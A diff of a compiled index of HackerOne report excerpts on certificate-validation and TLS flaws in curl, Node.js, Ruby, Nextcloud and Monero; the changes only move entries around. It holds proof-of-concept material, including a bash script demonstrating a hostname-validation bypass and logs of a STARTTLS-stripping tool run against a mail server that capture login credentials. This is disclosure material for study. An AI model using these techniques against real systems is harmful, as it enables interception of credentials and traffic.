@@ -527,30 +527,6 @@ THROW_WALLET_EXCEPTION_IF(tx_hash != txid, error::wallet_internal_error,
 bash /home/beni/Monero/reports/poc_spend_proof_txid_substitution.sh
 ```
 
-## #3752567 curl GnuTLS backend accepts a clientAuth-only certificate for HTTPS server authentication — curl — - — Improper Certificate Validation
-Source: `hackerone/reports/2026/3752567.md` (https://hackerone.com/reports/3752567)
-
-```
-gnutls_certificate_set_verify_flags(creds,
-                                    GNUTLS_VERIFY_ALLOW_X509_V1_CA_CRT);
-```
-
-```
-int rc = gnutls_certificate_verify_peers2(session, &verify_status);
-...
-verified = !(verify_status & GNUTLS_CERT_INVALID);
-if(verified)
-  infof(data, "  SSL certificate verified by GnuTLS");
-```
-
-```
-rc = (int)gnutls_x509_crt_check_hostname(x509_cert,
-                                         peer->sni ? peer->sni :
-                                         peer->dest->hostname);
-result = (!rc && config->verifyhost) ?
-  CURLE_PEER_FAILED_VERIFICATION : CURLE_OK;
-```
-
 ## #3463949 Missing AES-GCM Authentication Tag Validation and Improper Deprecation Handling — nodejs — - — Missing Required Cryptographic Step
 Source: `hackerone/reports/2025/3463949.md` (https://hackerone.com/reports/3463949)
 
@@ -593,6 +569,30 @@ console.log('Decrypted with truncated tag: ' + decryptedPlaintext);
 
 ```
     - Requires rotation of the encryption keys
+```
+
+## #3752567 curl GnuTLS backend accepts a clientAuth-only certificate for HTTPS server authentication — curl — - — Improper Certificate Validation
+Source: `hackerone/reports/2026/3752567.md` (https://hackerone.com/reports/3752567)
+
+```
+gnutls_certificate_set_verify_flags(creds,
+                                    GNUTLS_VERIFY_ALLOW_X509_V1_CA_CRT);
+```
+
+```
+int rc = gnutls_certificate_verify_peers2(session, &verify_status);
+...
+verified = !(verify_status & GNUTLS_CERT_INVALID);
+if(verified)
+  infof(data, "  SSL certificate verified by GnuTLS");
+```
+
+```
+rc = (int)gnutls_x509_crt_check_hostname(x509_cert,
+                                         peer->sni ? peer->sni :
+                                         peer->dest->hostname);
+result = (!rc && config->verifyhost) ?
+  CURLE_PEER_FAILED_VERIFICATION : CURLE_OK;
 ```
 
 ## #3784125 GnuTLS OCSP stapling accepts unrelated SingleResponse (no cert-ID binding) — curl — - — Improper Certificate Validation
@@ -721,6 +721,40 @@ STEP 7: Forge cert for ████████
   Signature verification: VALID -- forged cert is signed by rogue CA
 ```
 
+## #3455037 Certificate Hostname Validation Bypass via Leading Dot in Hostname — curl — - — Improper Certificate Validation
+Source: `hackerone/reports/2025/3455037.md` (https://hackerone.com/reports/3455037)
+
+```
+#!/bin/bash
+CURL="${1:-curl}"
+PORT=9443
+
+cat > /tmp/san.cnf << 'EOF'
+[req]
+distinguished_name = req_distinguished_name
+x509_extensions = v3_req
+prompt = no
+[req_distinguished_name]
+CN = *.test.local
+[v3_req]
+subjectAltName = DNS:*.test.local
+EOF
+
+openssl req -x509 -newkey rsa:2048 -keyout /tmp/wc.key -out /tmp/wc.crt -days 1 -nodes -config /tmp/san.cnf 2>/dev/null
+
+fuser -k $PORT/tcp 2>/dev/null
+sleep 1
+
+openssl s_server -accept $PORT -cert /tmp/wc.crt -key /tmp/wc.key -www </dev/null >/dev/null 2>&1 &
+PID=$!
+sleep 2
+
+$CURL -v --max-time 5 --cacert /tmp/wc.crt --resolve ".test.local:$PORT:127.0.0.1" "https://.test.local:$PORT/" 2>&1
+
+kill $PID 2>/dev/null
+rm -f /tmp/san.cnf /tmp/wc.key /tmp/wc.crt
+```
+
 ## #3739561 SSL session-cache peer key omits signature_algorithms: strict-sigalg handle silently resumes a permissive sibling's session — curl — - — Improper Certificate Validation
 Source: `hackerone/reports/2026/3739561.md` (https://hackerone.com/reports/3739561)
 
@@ -812,40 +846,6 @@ index 8ee14b66..17007b8b 100644
 
 ```
     !password_and_hashing(mysql, auth_plugin))
-```
-
-## #3455037 Certificate Hostname Validation Bypass via Leading Dot in Hostname — curl — - — Improper Certificate Validation
-Source: `hackerone/reports/2025/3455037.md` (https://hackerone.com/reports/3455037)
-
-```
-#!/bin/bash
-CURL="${1:-curl}"
-PORT=9443
-
-cat > /tmp/san.cnf << 'EOF'
-[req]
-distinguished_name = req_distinguished_name
-x509_extensions = v3_req
-prompt = no
-[req_distinguished_name]
-CN = *.test.local
-[v3_req]
-subjectAltName = DNS:*.test.local
-EOF
-
-openssl req -x509 -newkey rsa:2048 -keyout /tmp/wc.key -out /tmp/wc.crt -days 1 -nodes -config /tmp/san.cnf 2>/dev/null
-
-fuser -k $PORT/tcp 2>/dev/null
-sleep 1
-
-openssl s_server -accept $PORT -cert /tmp/wc.crt -key /tmp/wc.key -www </dev/null >/dev/null 2>&1 &
-PID=$!
-sleep 2
-
-$CURL -v --max-time 5 --cacert /tmp/wc.crt --resolve ".test.local:$PORT:127.0.0.1" "https://.test.local:$PORT/" 2>&1
-
-kill $PID 2>/dev/null
-rm -f /tmp/san.cnf /tmp/wc.key /tmp/wc.crt
 ```
 
 ## #713321 Exploiting Network and Timing Side-Channels to Break Monero Receiver Anonymity — monero — - — None
@@ -966,6 +966,57 @@ Source: `hackerone/reports/2025/3295650.md` (https://hackerone.com/reports/32956
     Regulatory & Compliance Risks: This level of exposure may trigger mandatory breach reporting and legal or regulatory actions, especially for downstream consumers subject to compliance standards.
 ```
 
+## #2961050 curl allows SSH connection even if host is not in known_hosts — curl — - — Improper Certificate Validation
+Source: `hackerone/reports/2025/2961050.md` (https://hackerone.com/reports/2961050)
+
+```
+              For SFTP and SCP, this option makes curl skip the known_hosts
+              verification.  known_hosts is a file normally stored in the
+              user's home directory in the ".ssh" subdirectory, which contains
+              hostnames and their public keys.
+```
+
+```
+$ curl --user foo sftp://localhost:2222
+Enter host password for user 'foo':
+Warning: Couldn't find a known_hosts file
+curl: (67) Login denied
+```
+
+```
+INFO:root:[pass] Authenticated username foo password bar
+```
+
+## #3418776 Silent TLS Trust Model Hijacking via `CURL_CA_BUNDLE` Environment Variable Leads to MITM — curl — - — Improper Certificate Validation
+Source: `hackerone/reports/2025/3418776.md` (https://hackerone.com/reports/3418776)
+
+```
+       * Login Credentials (Username, Password)
+       * API Keys and Authentication Tokens (Bearer Tokens)
+       * Session Cookies
+       * Personal and Financial Data
+       
+```
+
+## #387250 OpenSSL::X509::Name Equality Check Does Not Work, Patch included — ruby — - — Improper Certificate Validation
+Source: `hackerone/reports/2018/387250.md` (https://hackerone.com/reports/387250)
+
+```
+     result = ossl_x509name_cmp0(self, other);
+     if (result < 0) return INT2FIX(-1);
+```
+
+```
+     name0 = OpenSSL::X509::Name.new([["DC", "org"], ["DC", "ruby-lang"], ["CN", "bar.ruby-lang.org"]])
+     name1 = OpenSSL::X509::Name.new([["DC", "org"], ["DC", "ruby-lang"], ["CN", "bar.ruby-lang.org"]])
+     name2 = OpenSSL::X509::Name.new([["DC", "org"], ["DC", "ruby-lang"], ["CN", "baz.ruby-lang.org"]])
+```
+
+```
+     assert_equal true, name0 == name1
+     assert_equal true, name0.eql?(name1)
+```
+
 ## #3993973 HTTP Digest nonce reused across an https→http scheme change on the same handle — curl — - — None
 Source: `hackerone/reports/2026/3993973.md` (https://hackerone.com/reports/3993973)
 
@@ -1051,57 +1102,6 @@ Host: 127.0.0.1:18443
 Authorization: Digest username="alice", realm="testrealm", nonce="deadbeefcafe1234", uri="/", cnonce="...", nc=00000002, qop=auth, response="..."
 ```
 
-## #2961050 curl allows SSH connection even if host is not in known_hosts — curl — - — Improper Certificate Validation
-Source: `hackerone/reports/2025/2961050.md` (https://hackerone.com/reports/2961050)
-
-```
-              For SFTP and SCP, this option makes curl skip the known_hosts
-              verification.  known_hosts is a file normally stored in the
-              user's home directory in the ".ssh" subdirectory, which contains
-              hostnames and their public keys.
-```
-
-```
-$ curl --user foo sftp://localhost:2222
-Enter host password for user 'foo':
-Warning: Couldn't find a known_hosts file
-curl: (67) Login denied
-```
-
-```
-INFO:root:[pass] Authenticated username foo password bar
-```
-
-## #3418776 Silent TLS Trust Model Hijacking via `CURL_CA_BUNDLE` Environment Variable Leads to MITM — curl — - — Improper Certificate Validation
-Source: `hackerone/reports/2025/3418776.md` (https://hackerone.com/reports/3418776)
-
-```
-       * Login Credentials (Username, Password)
-       * API Keys and Authentication Tokens (Bearer Tokens)
-       * Session Cookies
-       * Personal and Financial Data
-       
-```
-
-## #387250 OpenSSL::X509::Name Equality Check Does Not Work, Patch included — ruby — - — Improper Certificate Validation
-Source: `hackerone/reports/2018/387250.md` (https://hackerone.com/reports/387250)
-
-```
-     result = ossl_x509name_cmp0(self, other);
-     if (result < 0) return INT2FIX(-1);
-```
-
-```
-     name0 = OpenSSL::X509::Name.new([["DC", "org"], ["DC", "ruby-lang"], ["CN", "bar.ruby-lang.org"]])
-     name1 = OpenSSL::X509::Name.new([["DC", "org"], ["DC", "ruby-lang"], ["CN", "bar.ruby-lang.org"]])
-     name2 = OpenSSL::X509::Name.new([["DC", "org"], ["DC", "ruby-lang"], ["CN", "baz.ruby-lang.org"]])
-```
-
-```
-     assert_equal true, name0 == name1
-     assert_equal true, name0.eql?(name1)
-```
-
 ## #2410774 CVE-2024-2379: QUIC certificate check bypass with wolfSSL — curl — - — Improper Certificate Validation
 Source: `hackerone/reports/2024/2410774.md` (https://hackerone.com/reports/2410774)
 
@@ -1152,17 +1152,6 @@ Source: `hackerone/reports/2024/2410774.md` (https://hackerone.com/reports/24107
 * Closing connection
 ```
 
-## #1699740 nextcloudcmd incorrectly trusts bad TLS certificates — nextcloud — - — Improper Certificate Validation
-Source: `hackerone/reports/2022/1699740.md` (https://hackerone.com/reports/1699740)
-
-```
-# nextcloudcmd --non-interactive -n ~/Nextcloud https://nextcloud.lan
-09-10 12:25:54:348 [ info nextcloud.sync.accessmanager ]:	2 "" "https://nextcloud.lan/ocs/v1.php/cloud/capabilities?format=json" has X-Request-ID "18ff47a0-a482-4456-a489-7aa747170c58"
-09-10 12:25:54:348 [ info nextcloud.sync.networkjob ]:	OCC::JsonApiJob created for "https://nextcloud.lan" + "ocs/v1.php/cloud/capabilities" ""
-09-10 12:25:54:545 [ info nextcloud.sync.account ]:	"SSL-Errors happened for url  \"https://nextcloud.lan/ocs/v1.php/cloud/capabilities?format=json\" \tError in  QSslCertificate(\"3\", [REDACTED] : \"The root certificate of the certificate chain is self-signed, and untrusted\" ( \"The root certificate of the certificate chain is self-signed, and untrusted\" ) \n " Certs are known and trusted! This is not an actual error.
-09-10 12:25:54:871 [ info nextcloud.sync.networkjob.jsonapi ]:	JsonApiJob of QUrl("https://nextcloud.lan/ocs/v1.php/cloud/capabilities?format=json") FINISHED WITH STATUS "OK"
-```
-
 ## #1178562 imap: StartTLS stripping attack (CVE-2016-0772). — ruby — - — Cryptographic Issues - Generic
 Source: `hackerone/reports/2021/1178562.md` (https://hackerone.com/reports/1178562)
 
@@ -1203,5 +1192,16 @@ $  python striptls.py -l 0.0.0.0:9999 -r imap.yandex.ru:143 -x IMAP.StripWithErr
 2021-04-28 18:43:27,349 - DEBUG    - <Session 0x7fd5850b3c10> [client] => [server][mangled] None
 2021-04-28 18:43:27,349 - DEBUG    - <Session 0x7fd5850b3c10> [client] => [server]          'RUBY0002 LOGIN myLOGIN myPASSWORD\r\n'
 ...
+```
+
+## #1699740 nextcloudcmd incorrectly trusts bad TLS certificates — nextcloud — - — Improper Certificate Validation
+Source: `hackerone/reports/2022/1699740.md` (https://hackerone.com/reports/1699740)
+
+```
+# nextcloudcmd --non-interactive -n ~/Nextcloud https://nextcloud.lan
+09-10 12:25:54:348 [ info nextcloud.sync.accessmanager ]:	2 "" "https://nextcloud.lan/ocs/v1.php/cloud/capabilities?format=json" has X-Request-ID "18ff47a0-a482-4456-a489-7aa747170c58"
+09-10 12:25:54:348 [ info nextcloud.sync.networkjob ]:	OCC::JsonApiJob created for "https://nextcloud.lan" + "ocs/v1.php/cloud/capabilities" ""
+09-10 12:25:54:545 [ info nextcloud.sync.account ]:	"SSL-Errors happened for url  \"https://nextcloud.lan/ocs/v1.php/cloud/capabilities?format=json\" \tError in  QSslCertificate(\"3\", [REDACTED] : \"The root certificate of the certificate chain is self-signed, and untrusted\" ( \"The root certificate of the certificate chain is self-signed, and untrusted\" ) \n " Certs are known and trusted! This is not an actual error.
+09-10 12:25:54:871 [ info nextcloud.sync.networkjob.jsonapi ]:	JsonApiJob of QUrl("https://nextcloud.lan/ocs/v1.php/cloud/capabilities?format=json") FINISHED WITH STATUS "OK"
 ```
 
